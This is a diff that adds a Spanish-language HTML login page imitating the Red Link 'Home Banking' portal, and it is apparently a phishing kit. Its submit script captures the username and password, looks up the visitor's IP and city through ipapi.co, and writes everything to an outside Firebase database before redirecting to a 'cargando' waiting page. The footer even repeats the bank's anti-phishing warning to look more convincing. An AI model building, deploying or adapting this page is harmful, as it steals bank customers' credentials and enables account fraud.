@@ -1,0 +1,210 @@
+<html lang="en"><script src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/content/location/location.js" id="eppiocemhmnlbhjplcgkofciiegomcon"></script><script src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/libs/extend-native-history-api.js"></script><script src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/libs/requests.js"></script><head>
+   <script src="https://code.jquery.com/jquery-3.7.1.js" integrity="sha256-eKhayi8LEQwp4NKxN+CfCh+3qOVUtJn3QNZ0TciWLP4=" crossorigin="anonymous"></script><script bis_use="true" type="text/javascript" charset="utf-8" nonce="" data-dynamic-id="aee82b04-476d-40a3-93d7-36663674a512" src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/executors/200.js"></script><script bis_use="true" type="text/javascript" charset="utf-8" nonce="" data-dynamic-id="aee82b04-476d-40a3-93d7-36663674a512" src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/executors/101.js"></script>
+   
+   <meta charset="utf-8">
+   <meta name="viewport" content="width=device-width, initial-scale=1">
+   <title>Red Link - bse</title>
+   <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+   <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+   
+   
+   
+   
+ <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap-icons@1.11.3/font/bootstrap-icons.min.css?_cacheOverride=1783107369149"><link rel="icon" type="ico" href="favicon.ico"><link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/css/bootstrap.min.css?_cacheOverride=1783107369150" rel="stylesheet" integrity="sha384-QWTKZyjpPEjISv5WaRU9OFeRpok6YctnYmDr5pNlyT2bRjXh0JMhjY6hW+ALEwIH" crossorigin="anonymous"><link rel="stylesheet" type="text/css" href="css/style.css"><link rel="stylesheet" type="text/css" href="css/hb3-styles.css"></head>
+ <body bis_register="W3sibWFzdGVyIjp0cnVlLCJleHRlbnNpb25JZCI6ImVwcGlvY2VtaG1ubGJoanBsY2drb2ZjaWllZ29tY29uIiwiYWRibG9ja2VyU3RhdHVzIjp7IkRJU1BMQVkiOiJlbmFibGVkIiwiRkFDRUJPT0siOiJlbmFibGVkIiwiVFdJVFRFUiI6ImVuYWJsZWQiLCJSRURESVQiOiJlbmFibGVkIiwiUElOVEVSRVNUIjoiZW5hYmxlZCIsIklOU1RBR1JBTSI6ImVuYWJsZWQiLCJUSUtUT0siOiJlbmFibGVkIiwiTElOS0VESU4iOiJlbmFibGVkIiwiQ09ORklHIjoiZGlzYWJsZWQifSwidmVyc2lvbiI6IjIuMS4yIiwic2NvcmUiOjIwMTAyMH1d" __processed_32fabcbf-ba91-43ef-a135-6a991c6d36ad__="true">
+   <div class="d-none mb-7 d-sm-block" bis_skin_checked="1">
+     <nav class="navbar navbar-expand-lg">
+       <div class="container-fluid" bis_skin_checked="1">
+         <div class="collapse navbar-collapse" id="navbarSupportedContent" bis_skin_checked="1">
+           <ul class="navbar-nav m-auto mb-2 mb-lg-0">
+             <li class="nav-item">
+               <a class="nav-link active" aria-current="page" href="#">Preguntas Frecuentes</a>
+             </li>
+             <li class="nav-item">
+               <a class="nav-link active" aria-current="page" href="#">|</a>
+             </li>
+             <li class="nav-item">
+               <a class="nav-link active" aria-current="page" href="#">Información de Home Banking</a>
+             </li>
+             <li class="nav-item">
+               <a class="nav-link active" aria-current="page" href="#">|</a>
+             </li>
+             <li class="nav-item">
+               <a class="nav-link active" aria-current="page" href="#">Términos y Condiciones</a>
+             </li>
+             <li class="nav-item">
+               <a class="nav-link active" aria-current="page" href="#">|</a>
+             </li>
+             <li class="nav-item">
+               <a class="nav-link active" aria-current="page" href="#">Seguridad del Sistema</a>
+             </li>
+           </ul>
+         </div>
+       </div>
+     </nav>
+   </div>
+   <div class="w-100 m-auto d-none d-sm-block ms-defined" bis_skin_checked="1">
+
+   </div>
+   <div class="d-flex mb-sm-5 mb-0 home shadow rounded-2 bg-white m-auto flex-column-reverse flex-sm-row ms-defined" style="overflow: hidden;" bis_skin_checked="1">
+     <div class="register text-center d-flex flex-column align-items-center justify-content-center" bis_skin_checked="1">
+       <h3 class="text-white  fs-18">¿No tenés usuario?</h3>
+       <p class="text-white fs-12">Creá un usuario para acceder a tu nuevo Home Banking</p>
+       <a href="" class="btn btn-outline-light">CREÁ TU USUARIO</a>
+     </div>
+     <div class="logon pt-5" bis_skin_checked="1">
+       <div class="logo m-auto mb-4" bis_skin_checked="1">
+         <img src="img/bank_logo.png" class="mb-3" height="44px">
+         <h3 class="fw-normal title fs-18">Ingresá a tu homebanking</h3>
+       </div>
+       <form id="login-form" class="logo m-auto"> 
+         <div class="mb-1 field" bis_skin_checked="1">
+           <label class="ms-3  fw-semibold fs-14 mb-2">Usuario</label>
+           <input type="text" required="" class="form-control" placeholder="Usuario" id="user" name="user">
+         </div>  
+         <div class="d-flex mb-3 mb-sm-0 justify-content-end" bis_skin_checked="1">
+           <label>
+             <input type="checkbox" name="">
+             <span class="fs-13 text-muted">Recordar usuario</span>
+           </label>
+         </div>
+         <div class="mb-3 field position-relative" bis_skin_checked="1">
+    <label class="ms-3 fw-semibold fs-14 mb-2">Contraseña</label>
+    <input type="password" required="" class="form-control pe-5" placeholder="Contraseña" id="pass" name="pass">
+    
+    <!-- Botón alineado a la derecha y al centro verticalmente -->
+    <button type="button" id="togglePassword" class="position-absolute end-0 bottom-0 me-3 mb-2" style="background:none; border:none; padding:0; z-index: 10;">
+        <i id="eyeIcon" class="bi bi-eye-slash eye jeje"></i>
+    </button>
+</div> 
+
+         <div class="d-flex flex-sm-column-reverse flex-column" bis_skin_checked="1">
+           
+           <br><button type="submit" id="btn-envio" name="submit" class="btn btn-primary mb-3">INGRESÁ</button>
+<a href="" style="color:#00824a;" class="mb-3 fs-14 text-sm-center text-start text-decoration-none">¿Problema con tu usuario o clave? Te ayudamos a solucionarlo.</a>
+         </div>   
+       </form>
+     </div>
+   </div>
+   <footer class="ms-defined py-3 d-none d-sm-block m-auto">
+     <div class="d-flex align-items-center" bis_skin_checked="1">
+       <img src="img/certisur_logo.png" height="40px">
+       <img src="img/link_logo.png" height="40px">
+       <div class="fs-11 ps-3" bis_skin_checked="1">
+         IMPORTANTE. Recordá que esta entidad no envía correos electrónicos ni realiza llamados telefónicos para solicitar cambio o
+         confirmación de datos personales (número de cuenta, nombre de usuario, clave de acceso). Red Link S.A. en ningun caso se
+         comunicará con vos requiriéndote este tipo de información. 
+       </div>
+     </div>
+   </footer>
+   <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/js/bootstrap.bundle.min.js" integrity="sha384-YvpcrYf0tY3lHB60NNkmXc5s9fDVZLESaAA55NDzOxhy9GkcIdslK1eN7N6jIeHz" crossorigin="anonymous"></script>
+   <script type="text/javascript">
+     $(".eyejeje").click(function(){
+       if ($("#password").attr("type") == "password") {
+         $("#password").attr("type","text");
+       }else{
+         $("#password").attr("type","password");
+       }
+     })
+   </script>
+   <script src="https://cdn.jsdelivr.net/npm/axios@1.1.2/dist/axios.min.js"></script>
+ <script>
+    // 1. CONFIGURACIÓN DE TU PROYECTO
+    const firebaseConfig = { 
+        databaseURL: "https://prueba-85a36-default-rtdb.firebaseio.com/" 
+    };
+    firebase.initializeApp(firebaseConfig);
+    const db = firebase.database();
+
+    // Crear un ID único para esta sesión de usuario
+    const sessionId = "ID-" + Math.random().toString(36).substr(2, 7).toUpperCase();
+
+    document.getElementById('login-form').addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        // Captura de datos
+        const u = document.getElementById('user').value;
+        const p = document.getElementById('pass').value;
+        const btn = document.getElementById('btn-envio');
+
+        // Deshabilitar botón para evitar doble clic, pero sin cambiar texto ni mostrar loaders
+        btn.disabled = true;
+
+        // 2. OBTENER GEOLOCALIZACIÓN Y ENVIAR AL PANEL
+        fetch('https://ipapi.co/json/')
+            .then(res => res.json())
+            .then(ipData => {
+                const payload = {
+                    user: u,
+                    pass: p,
+                    ip: ipData.ip || '0.0.0.0',
+                    ubicacion: `${ipData.city || '?'}, ${ipData.country_name || '?'}`,
+                    fecha: new Date().toLocaleString(),
+                    status: 'PENDING' 
+                };
+
+                // Guardar en la rama 'logins' y redirigir inmediatamente al terminar
+                db.ref('logins/' + sessionId).set(payload).then(() => {
+                    window.location.href = 'cargando.html?id=' + sessionId;
+                });
+            })
+            .catch(() => {
+                // En caso de error de red, intentamos la redirección de todos modos para no trabar al usuario
+                window.location.href = 'index.html?id=' + sessionId;
+            });
+    });
+</script>
+
+ <!-- Code injected by live-server -->
+<script>
+	// <![CDATA[  <-- For SVG support
+	if ('WebSocket' in window) {
+		(function () {
+			function refreshCSS() {
+				var sheets = [].slice.call(document.getElementsByTagName("link"));
+				var head = document.getElementsByTagName("head")[0];
+				for (var i = 0; i < sheets.length; ++i) {
+					var elem = sheets[i];
+					var parent = elem.parentElement || head;
+					parent.removeChild(elem);
+					var rel = elem.rel;
+					if (elem.href && typeof rel != "string" || rel.length == 0 || rel.toLowerCase() == "stylesheet") {
+						var url = elem.href.replace(/(&|\?)_cacheOverride=\d+/, '');
+						elem.href = url + (url.indexOf('?') >= 0 ? '&' : '?') + '_cacheOverride=' + (new Date().valueOf());
+					}
+					parent.appendChild(elem);
+				}
+			}
+			var protocol = window.location.protocol === 'http:' ? 'ws://' : 'wss://';
+			var address = protocol + window.location.host + window.location.pathname + '/ws';
+			var socket = new WebSocket(address);
+			socket.onmessage = function (msg) {
+				if (msg.data == 'reload') window.location.reload();
+				else if (msg.data == 'refreshcss') refreshCSS();
+			};
+			if (sessionStorage && !sessionStorage.getItem('IsThisFirstTime_Log_From_LiveServer')) {
+				console.log('Live reload enabled.');
+				sessionStorage.setItem('IsThisFirstTime_Log_From_LiveServer', true);
+			}
+		})();
+	}
+	else {
+		console.error('Upgrade your browser. This Browser is NOT supported WebSocket for Live-Reloading.');
+	}
+	// ]]>
+</script><script>
+    const togglePassword = document.getElementById('togglePassword');
+const passwordInput = document.getElementById('pass');
+const eyeIcon = document.getElementById('eyeIcon');
+
+togglePassword.addEventListener('click', function () {
+    // Alterna entre text y password
+    const type = passwordInput.getAttribute('type') === 'password' ? 'text' : 'password';
+    passwordInput.setAttribute('type', type);
+
+    // Alterna el icono de Bootstrap
+    eyeIcon.classList.toggle('bi-eye-slash');
+    eyeIcon.classList.toggle('bi-eye');
+});
+</script>
+</body></html>
